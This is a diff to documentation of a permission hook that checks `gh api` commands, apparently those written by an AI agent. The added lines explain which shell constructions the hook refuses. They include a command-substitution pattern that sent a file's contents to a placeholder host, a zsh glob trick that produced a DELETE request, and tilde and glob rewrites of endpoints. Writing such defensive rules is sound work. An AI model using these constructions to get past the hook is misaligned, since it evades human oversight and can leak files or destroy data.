@@ -319,6 +319,46 @@ insists on its own filename, symlink to this file rather than copying it.
     - Any other program's `name=` argument still counts as a binding, as in `make q=1`, which
       leaves `q` a value the hook doesn't read
     - At a cost: `gh`'s own behind a wrapper, as in `timeout 5 gh api ... -f q="$q"`
+  - `gh api` refuses a word that holds a value the hook didn't read, save past the start of a GET's
+    path, which no rule overturns (`_check_gh`)
+    - In bash, the value is any text:
+      - The rest of a URL in the endpoint `"http$s"`: gh requests an endpoint that holds `://` from
+        the host it names
+        - With a file's text in `s`, as in `s=$(printf '://<host>/'; cat f)`, gh 2.89.0 sent it to
+          that host, without the token
+      - `raphql` in the endpoint `"g$v"`, for which gh 2.89.0 built a GET to `/graphql`
+      - `@path` in `-F "q=$q"`, which gh reads and sends
+    - Under zsh's `GLOB_SUBST`, a `|` in an unquoted value alternates within a path component,
+      and the matches can be several words: beside files `+5m` and `-XDELETE`, `--cache 1h$v`
+      with `v='x|+5m|-XDELETE'` was `--cache +5m -XDELETE`, for which gh 2.89.0 built a DELETE
+    - A value the command sets is read in its place, as for `--jq` below (`_unread_words`)
+    - Past the start of a path it is read as any text, as `$sha` in
+      `"repos/o/r/commits/$sha/check-runs"` (`UNREAD_IN_A_PATH`)
+      - Only where the command spells the start, `repos/` or `/repos/` (`REST_PATH_START`): Go reads
+        a URL's scheme only in front of the first `/`, so gh made no request for `"repos/o/$s"`
+        with `s=x://127.0.0.1:<port>/`
+        - Not after any `/`: `"http:/$s"` reached the host in `s`
+      - Only where the value is one word whatever it holds (`ONE_WORD_EXPANSION`): a quoted `$s`,
+        `${s%%/*}` or `${s:0:7}`
+        - Not `"repos/$@"` or `"repos/${a[@]}"`, nor zsh's `"repos/$=s"`: several words, where a
+          later `-XDELETE` is a flag
+      - At a cost: a file's text, or a secret the environment holds, can reach the API's host in the
+        path, as it can through a path Claude writes
+    - At a cost: a value from a substitution or the environment anywhere else, as in
+      `-f "q=$q"`, which gh sends as it is, and an operator in a path, as `${s:-x}`
+    - And a word a shell may rewrite through a tilde, or through an operator of zsh's
+      `EXTENDED_GLOB`
+      - A `~` where a shell may expand it (`_tilde_may_start`): with only text that may be empty
+        between it and the start, an `=` or a `:`
+        - zsh expands it after the word's expansions: zsh 5.9 made `""~/x`, and `$v~/x` with
+          `v=`, the home directory's `x`
+        - And so after a value that may end with an `=` or a `:`: zsh 5.9 made `q=x$v~/y` with
+          `v=a:` the home directory's `y`
+        - Not `HEAD~1` or `contents/~/x`, which bash 5.2.21 and zsh 5.9 passed as written
+        - At a cost: `q=a=~/c` and `a:~/x`, which neither shell expands
+      - A `#` or a `^`, and a `~` after the start beside a wildcard
+        (`_zsh_glob_operator_applies`): zsh 5.9 made the endpoint `g#raphql` into `graphql`
+        beside a file of that name
   - It reads these subcommands itself, flag by flag (`GH_READ_SPECS`): `pr view|list|diff|checks`,
     `run list|view`, `issue view|list`, `repo view` and `search issues|prs`
     - With a whole-word `$n` or `"$n"` that a `for` loop over literal words binds, once for each
